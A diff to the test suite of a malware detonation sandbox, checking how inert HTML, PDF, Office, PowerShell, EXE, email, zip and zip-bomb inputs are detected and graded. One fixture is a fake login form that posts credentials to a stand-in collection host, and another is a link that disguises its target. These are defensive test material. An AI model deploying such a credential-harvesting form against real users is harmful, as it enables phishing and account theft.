@@ -10,12 +10,16 @@ import { createServer, request } from 'node:http';
 import { existsSync, mkdirSync, mkdtempSync, readFileSync, readdirSync, rmSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
+import { fileURLToPath } from 'node:url';
+import zlib from 'node:zlib';
 import {
   allowedEnv, buildContainerArgs, createContainerLedger, dockerExec, homeVolumeCreateArgs, quotaHomeVolumeCreateArgs, reap, runContainer, runSeed, startHome, teardown,
   verifyIsolation,
 } from '../backend/detonation/containers.mjs';
 import { isValidPng } from '../backend/detonation/analysis-loop.mjs';
 import { createJobController } from '../backend/detonation/jobs.mjs';
+import { detectType } from '../backend/detonation/filetype.mjs';
+import { evaluate } from '../backend/detonation/findings.mjs';
 import { createDetonationRoutes } from '../backend/detonation/routes.mjs';
 import { hashFile } from '../backend/detonation/receipts.mjs';
 import { createStages } from '../backend/detonation/stages.mjs';
@@ -44,15 +48,14 @@ const leftovers = jobId => [docker('ps', '-a', '-q', '--filter', jobLabel(jobId)
  * instead of the runner), fail every `docker rm`, read the canary from the seed bind mount, and remember `docker inspect` output.
  */
 function instrumentedDocker({ entrypoints = {}, failRm = false } = {}) {
-  const seen = { token: null, inspected: [] };
+  const seen = { token: null, inspected: [], calls: [] };
   const exec = async (args, options) => {
+    seen.calls.push(args);
     if (failRm && args[0] === 'rm') return { code: 1, stdout: '', stderr: 'removal forced to fail', timedOut: false, truncated: false };
-    if (args[0] === 'run') {
-      const seed = args.find(arg => arg.endsWith(',dst=/seed,readonly'));
-      if (seed) seen.token = /AKIA([A-Z0-9]{10})FAKE00/.exec(readFileSync(join(/src=([^,]+)/.exec(seed)[1], '.aws', 'credentials'), 'utf8'))?.[1] ?? null;
-    }
     let sent = args;
     if (args[0] === 'create') {
+      const seed = args.find(arg => arg.endsWith(',dst=/seed,readonly'));
+      if (seed) seen.token = /AKIA([A-Z0-9]{10})FAKE00/.exec(readFileSync(join(/src=([^,]+)/.exec(seed)[1], '.aws', 'credentials'), 'utf8'))?.[1] ?? null;
       const entrypoint = entrypoints[args.find(arg => arg.startsWith('detonation-ocean.role='))?.split('=')[1]];
       const image = args.findIndex(arg => arg.startsWith('detonation-ocean/'));
       if (entrypoint) sent = [...args.slice(0, image), '--entrypoint', entrypoint, ...args.slice(image)];
@@ -137,6 +140,12 @@ describe('live pipeline (docker + gVisor, harmless commands only)', { skip: miss
     assert.deepEqual(readdirSync(join(dataDir, 'jobs')), []);
     assert.equal(existsSync(join(LOG_ROOT, detonateId(seen))), false, 'the trace log directory is deleted after parsing');
     assert.ok(job.report.verdict.signals.includes('incomplete'), 'an unsupported type is inspected only');
+    // 7.3: the home volume is the 128 MB tmpfs and a verified holder keeps it mounted from the seed to the collector.
+    assert.deepEqual(seen.calls.find(args => args[0] === 'volume' && args[1] === 'create'), quotaHomeVolumeCreateArgs(jobId));
+    const created = seen.calls.filter(args => args[0] === 'create').map(args => args[args.indexOf('--name') + 1]);
+    assert.deepEqual(created, [`do-${jobId}-holder`, `do-${jobId}-seed`, `do-${jobId}-detonate-i0-a1`, `do-${jobId}-collect-i0-a1`], 'holder first, then seed, detonate and collect');
+    assert.ok(!seen.calls.some(args => args[0] === 'run'), 'no unverified docker run');
+    assert.equal(seen.calls.find(args => args[0] === 'rm').at(-1), JSON.parse(seen.inspected.find(item => item.name.endsWith('-holder')).json)[0].Id, 'teardown removes the holder first');
     rmSync(dataDir, { recursive: true, force: true });
   });
 
@@ -304,6 +313,175 @@ describe('live analysis artifacts and trace log cleanup (docker + gVisor, projec
   });
 });
 
+// M4 runner kinds. Inputs are inert and written in this block (a plain page, a form that posts to a .invalid host, a text PDF, a stored zip,
+// a docx with no macro, a one-line ps1, an email, `inert.exe` built from tests/fixtures/detonation/exe/inert.c). Nothing from samples/ runs.
+describe('live runner kinds (M4: browser, static, office, emulator, unpack; inert inputs only)', { skip: missing ?? false }, () => {
+  const INERT_EXE = readFileSync(new URL('./fixtures/detonation/exe/inert.exe', import.meta.url));
+  const PAGE = '<!doctype html><html><head><title>Inert</title></head><body><h1 id="h">Hello</h1><p>Plain page.</p></body></html>\n';
+  const FORM = '<!doctype html><html><body><form action="http://collect.example.invalid/post" method="post"><input name="user" type="text"><input name="pass" type="password"><button type="submit">Sign in</button></form></body></html>\n';
+  const TEXT_PDF = Buffer.from('%PDF-1.4\n1 0 obj\n<< /Type /Catalog /Pages 2 0 R >>\nendobj\n2 0 obj\n<< /Type /Pages /Kids [3 0 R] /Count 1 >>\nendobj\n3 0 obj\n<< /Type /Page /Parent 2 0 R /MediaBox [0 0 200 200] /Contents 4 0 R /Resources << /Font << /F1 5 0 R >> >> >>\nendobj\n4 0 obj\n<< /Length 44 >>\nstream\nBT /F1 12 Tf 20 100 Td (Inert text) Tj ET\nendstream\nendobj\n5 0 obj\n<< /Type /Font /Subtype /Type1 /BaseFont /Helvetica >>\nendobj\ntrailer\n<< /Size 6 /Root 1 0 R >>\n%%EOF\n');
+  const EML = Buffer.from('From: A <a@example.invalid>\r\nTo: B <b@example.invalid>\r\nSubject: inert\r\nMIME-Version: 1.0\r\nContent-Type: multipart/mixed; boundary="b1"\r\n\r\n--b1\r\nContent-Type: text/html; charset="utf-8"\r\n\r\n<html><body><p>See <a href="http://evil.example.invalid/x">http://good.example.invalid/</a></p></body></html>\r\n--b1\r\nContent-Type: text/plain; name="note.txt"\r\nContent-Disposition: attachment; filename="note.txt"\r\n\r\nhello attachment\r\n--b1--\r\n');
+
+  // A zip with stored (uncompressed) entries; enough for the type detector, 7zz and LibreOffice.
+  function storedZip(entries) {
+    const locals = [];
+    const central = [];
+    let offset = 0;
+    for (const [name, text] of Object.entries(entries)) {
+      const data = Buffer.from(text);
+      const nameBytes = Buffer.from(name);
+      const head = Buffer.alloc(30);
+      head.writeUInt32LE(0x04034b50, 0);
+      head.writeUInt16LE(20, 4);
+      head.writeUInt32LE(zlib.crc32(data), 14);
+      head.writeUInt32LE(data.length, 18);
+      head.writeUInt32LE(data.length, 22);
+      head.writeUInt16LE(nameBytes.length, 26);
+      const entry = Buffer.alloc(46);
+      entry.writeUInt32LE(0x02014b50, 0);
+      entry.writeUInt16LE(20, 4);
+      entry.writeUInt16LE(20, 6);
+      head.copy(entry, 16, 14, 26);
+      entry.writeUInt16LE(nameBytes.length, 28);
+      entry.writeUInt32LE(offset, 42);
+      locals.push(head, nameBytes, data);
+      central.push(entry, nameBytes);
+      offset += head.length + nameBytes.length + data.length;
+    }
+    const directory = Buffer.concat(central);
+    const end = Buffer.alloc(22);
+    end.writeUInt32LE(0x06054b50, 0);
+    end.writeUInt16LE(central.length / 2, 8);
+    end.writeUInt16LE(central.length / 2, 10);
+    end.writeUInt32LE(directory.length, 12);
+    end.writeUInt32LE(offset, 16);
+    return Buffer.concat([...locals, directory, end]);
+  }
+  const DOCX = storedZip({
+    '[Content_Types].xml': '<?xml version="1.0" encoding="UTF-8"?><Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types"><Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/><Default Extension="xml" ContentType="application/xml"/><Override PartName="/word/document.xml" ContentType="application/vnd.openxmlformats-officedocument.wordprocessingml.document.main+xml"/></Types>',
+    '_rels/.rels': '<?xml version="1.0" encoding="UTF-8"?><Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships"><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/officeDocument" Target="word/document.xml"/></Relationships>',
+    'word/document.xml': '<?xml version="1.0" encoding="UTF-8"?><w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main"><w:body><w:p><w:r><w:t>Inert document</w:t></w:r></w:p></w:body></w:document>',
+  });
+
+  const coverage = job => job.events.filter(item => item.event === 'coverage').map(item => item.data);
+  const clean = async result => {
+    assert.deepEqual(leftovers(result.jobId), ['', ''], 'no container or volume carries the job label');
+    assert.equal(existsSync(join(LOG_ROOT, detonateId(result.seen))), false, 'the trace log directory is deleted');
+    rmSync(result.dataDir, { recursive: true, force: true });
+  };
+  const finished = (result, ...kinds) => {
+    assert.equal(result.job.state, 'done', result.job.error ?? '');
+    assert.ok(result.job.report.receipt.containers.every(item => item.network === 'none'), 'every container ran with no network');
+    for (const kind of kinds) assert.ok(coverage(result.job).some(event => event.steps.some(step => step.step === kind)), `a coverage step ${kind}`);
+  };
+
+  test('html: a plain page renders in headless Chromium with no network: Sunlight, complete, screenshots taken', async () => {
+    const result = await runPipeline({ file: Buffer.from(PAGE), claimedName: 'page.html' });
+    finished(result, 'run');
+    const { verdict } = result.job.report;
+    assert.deepEqual([verdict.depth, verdict.complete, verdict.findings], ['sunlight', true, []]);
+    assert.deepEqual(result.job.report.evidence.filter(item => item.source === 'browser'), []);
+    await clean(result);
+  });
+
+  test('html: a login form is filled with dana@example.invalid and the per-job canary credential; the post is blocked: Midnight, fake-login and exfil-attempt', async () => {
+    const result = await runPipeline({ file: Buffer.from(FORM), claimedName: 'login.html' });
+    finished(result, 'run');
+    const { verdict, evidence } = result.job.report;
+    assert.equal(verdict.depth, 'midnight');
+    assert.deepEqual(verdict.findings.map(finding => finding.id).sort(), ['exfil-attempt', 'fake-login']);
+    const blocked = evidence.find(item => item.kind === 'request-blocked');
+    assert.equal(blocked.url, 'http://collect.example.invalid/post');
+    assert.ok(blocked.body.includes(`CorrectHorse-${result.seen.token}`) && blocked.body.includes('dana%40example.invalid'), 'the typed credential carries the canary');
+    assert.equal(evidence.find(item => item.kind === 'form-submit').typedCredential, true);
+    await clean(result);
+  });
+
+  test('pdf: pdfid and pdf-parser find nothing in a text PDF; the PDF is not rendered; the verdict is not Twilight for an exploit', async () => {
+    const result = await runPipeline({ file: TEXT_PDF, claimedName: 'text.pdf' });
+    finished(result, 'static');
+    const { verdict, evidence } = result.job.report;
+    assert.ok(!evidence.some(item => item.kind === 'exploit-indicator'));
+    assert.deepEqual(verdict.findings, []);
+    assert.ok(!verdict.signals.includes('exploit-unproven'));
+    await clean(result);
+  });
+
+  test('office: olevba finds no macro in a plain docx and LibreOffice opens it headless', async () => {
+    const result = await runPipeline({ file: DOCX, claimedName: 'inert.docx' });
+    finished(result, 'static', 'run');
+    const { verdict, evidence } = result.job.report;
+    assert.deepEqual(verdict.findings, []);
+    assert.ok(!evidence.some(item => item.kind === 'exploit-indicator' || item.kind === 'emulation-stopped'), 'no macro and LibreOffice opened it');
+    await clean(result);
+  });
+
+  test('ps1: PowerShell 7 runs a one-line script; static hits are empty', async () => {
+    const result = await runPipeline({ file: Buffer.from('Write-Output "hello from an inert script"\n'), claimedName: 'hello.ps1' });
+    finished(result, 'static', 'run');
+    assert.deepEqual([result.job.report.verdict.depth, result.job.report.verdict.complete, result.job.report.verdict.findings], ['sunlight', true, []]);
+    await clean(result);
+  });
+
+  test('exe: Speakeasy emulates a program that only returns; nothing is flagged and nothing is written outside the emulator', async () => {
+    const result = await runPipeline({ file: INERT_EXE, claimedName: 'inert.exe' });
+    finished(result, 'emulate');
+    const { verdict, evidence } = result.job.report;
+    assert.equal(result.job.report.file.path, 'emulate');
+    assert.deepEqual(verdict.findings, []);
+    assert.ok(evidence.some(item => item.source === 'emulator' && item.kind === 'api-call'), 'API calls were recorded');
+    await clean(result);
+  });
+
+  test('zip: a one-entry archive is unpacked in the container and its page is detonated as a child item (item 1)', async () => {
+    const result = await runPipeline({ file: storedZip({ 'page.html': PAGE }), claimedName: 'one.zip' });
+    finished(result, 'unwrap', 'run');
+    const steps = coverage(result.job);
+    assert.deepEqual(steps.map(event => [event.item, event.parent]), [[0, null], [1, 0]]);
+    assert.equal(result.job.report.receipt.containers.filter(item => item.role === 'detonate').length, 2, 'one detonate container per item');
+    assert.deepEqual([result.job.report.verdict.depth, result.job.report.verdict.complete], ['sunlight', true]);
+    await clean(result);
+  });
+
+  test('eml: the body link that hides its host is a phishing indicator and the attachment is a child item', async () => {
+    const result = await runPipeline({ file: EML, claimedName: 'inert.eml' });
+    finished(result, 'unwrap');
+    const { evidence } = result.job.report;
+    assert.ok(evidence.some(item => item.kind === 'phishing-indicator' && item.indicator === 'link text differs from target host'));
+    assert.ok(coverage(result.job).some(event => event.item === 1 && event.parent === 0), 'note.txt is item 1');
+    await clean(result);
+  });
+
+  test('AT-13: a nested zip bomb stops at the unpack caps with `incomplete`, never fills the disk and the job completes', async () => {
+    const dir = mkdtempSync(join(tmpdir(), 'do-bomb-'));
+    try {
+      const made = spawnSync('node', ['tools/make-samples.mjs', '--bomb', dir], { cwd: fileURLToPath(new URL('..', import.meta.url)), encoding: 'utf8' });
+      assert.equal(made.status, 0, made.stderr);
+      const started = Date.now();
+      const result = await runPipeline({ file: readFileSync(join(dir, 'bomb.zip')), claimedName: 'bomb.zip' });
+      assert.ok(Date.now() - started < 180_000, 'inside the whole-job cap');
+      finished(result, 'unwrap');
+      const stopped = result.job.report.evidence.filter(item => item.kind === 'emulation-stopped' && /^unpack-/.test(item.reason));
+      assert.ok(stopped.length >= 1, 'an unpack cap stopped the run');
+      assert.equal(result.job.report.verdict.complete, false);
+      assert.ok(result.job.report.verdict.signals.includes('incomplete'));
+      assert.ok(!result.job.report.verdict.findings.some(finding => finding.id === 'resource-hijack'));
+      await clean(result);
+    } finally {
+      rmSync(dir, { recursive: true, force: true });
+    }
+  });
+
+  test('AT-14: content that is HTML named invoice.pdf.html is detected as html with claimed extension pdf and gets type-mismatch; it is not rendered', () => {
+    // Detection and rules only: the pipeline is not run, so no page is rendered.
+    const typed = detectType(Buffer.from(FORM), 'invoice.pdf.html');
+    assert.deepEqual([typed.detectedType, typed.claimedExtension, typed.mismatch, typed.path], ['html', 'pdf', true, 'run']);
+    const verdict = evaluate({ evidence: [{ id: 'ev-1', source: 'identify', kind: 'type-mismatch', detail: 'x', at: '2026-01-01T00:00:00.000Z', detectedType: typed.detectedType, claimedExtension: typed.claimedExtension }], path: 'inspect', canaryTokens: [] });
+    assert.ok(verdict.signals.includes('type-mismatch'));
+    assert.equal(verdict.depth, 'twilight');
+  });
+});
+
 // Samples: everything below executes files from samples/ inside the sandbox. Do not enable without the safety amendment.
 describe('samples (requires DETONATION_LIVE_SAMPLES=1)', { skip: process.env.DETONATION_LIVE_SAMPLES !== '1' ? 'set DETONATION_LIVE_SAMPLES=1 after the safety amendment' : (missing ?? false) }, () => {
   const sample = name => readFileSync(new URL(name, SAMPLES));
@@ -375,6 +553,64 @@ describe('samples (requires DETONATION_LIVE_SAMPLES=1)', { skip: process.env.DET
     assert.equal(job.report.verdict.depth, 'sunlight');
     assert.equal(job.report.verdict.complete, true);
     assert.deepEqual(findingIds(job), []);
+  });
+
+  // M4 samples (README "Scripts and documents"). The Wine samples (hello.vbs, hello.bat, bin/*.exe) are not part of M4.
+  const severity = job => job.report.verdict;
+  const hasSignal = (job, id) => severity(job).signals.includes(id);
+
+  test('M4: invoice.pdf.html is Midnight with fake-login and exfil-attempt, and carries type-mismatch (AT-14)', async () => {
+    const { job } = await run('invoice.pdf.html');
+    assert.equal(job.state, 'done', job.error ?? '');
+    assert.equal(severity(job).depth, 'midnight');
+    assert.deepEqual(findingIds(job), ['exfil-attempt', 'fake-login']);
+    assert.ok(hasSignal(job, 'type-mismatch'));
+  });
+
+  test('M4: bundle.zip is Twilight (obfuscated): clean-chart.py and obfuscated-hello.ps1 run as child items', async () => {
+    const { job } = await run('bundle.zip');
+    assert.equal(job.state, 'done', job.error ?? '');
+    assert.equal(severity(job).depth, 'twilight');
+    assert.ok(hasSignal(job, 'obfuscated'));
+    assert.deepEqual(findingIds(job), []);
+    assert.equal(job.report.receipt.containers.filter(item => item.role === 'detonate').length, 3, 'the zip and two entries');
+  });
+
+  test('M4: report.pdf is Twilight: pdfid finds /OpenAction, /JS and /JavaScript, harm unproven', async () => {
+    const { job } = await run('report.pdf');
+    assert.equal(job.state, 'done', job.error ?? '');
+    assert.equal(severity(job).depth, 'twilight');
+    assert.ok(hasSignal(job, 'exploit-unproven'));
+    const indicators = job.report.evidence.filter(item => item.kind === 'exploit-indicator').map(item => item.indicator);
+    for (const name of ['pdf /OpenAction', 'pdf /JS', 'pdf /JavaScript']) assert.ok(indicators.includes(name), name);
+    assert.deepEqual(findingIds(job), []);
+  });
+
+  test('M4: budget.docm is Twilight: olevba finds the AutoOpen macro, harm unproven', async () => {
+    const { job } = await run('budget.docm');
+    assert.equal(job.state, 'done', job.error ?? '');
+    assert.equal(severity(job).depth, 'twilight');
+    assert.ok(hasSignal(job, 'exploit-unproven'));
+    assert.ok(job.report.evidence.some(item => item.kind === 'exploit-indicator' && /AutoOpen/.test(item.indicator)));
+  });
+
+  test('M4: hello.html is Sunlight, complete', async () => {
+    const { job } = await run('hello.html');
+    assert.equal(job.state, 'done', job.error ?? '');
+    assert.deepEqual([severity(job).depth, severity(job).complete, findingIds(job)], ['sunlight', true, []]);
+  });
+
+  test('M4: badge.svg is Sunlight, complete', async () => {
+    const { job } = await run('badge.svg');
+    assert.equal(job.state, 'done', job.error ?? '');
+    assert.deepEqual([severity(job).depth, severity(job).complete, findingIds(job)], ['sunlight', true, []]);
+  });
+
+  test('M4: notice.eml is Sunlight when the attachment run completes (its bundle.zip is unpacked to clean-chart.py)', async () => {
+    const { job } = await run('notice.eml');
+    assert.equal(job.state, 'done', job.error ?? '');
+    assert.deepEqual([severity(job).depth, findingIds(job)], ['sunlight', []]);
+    assert.equal(severity(job).complete, true);
   });
 });
 
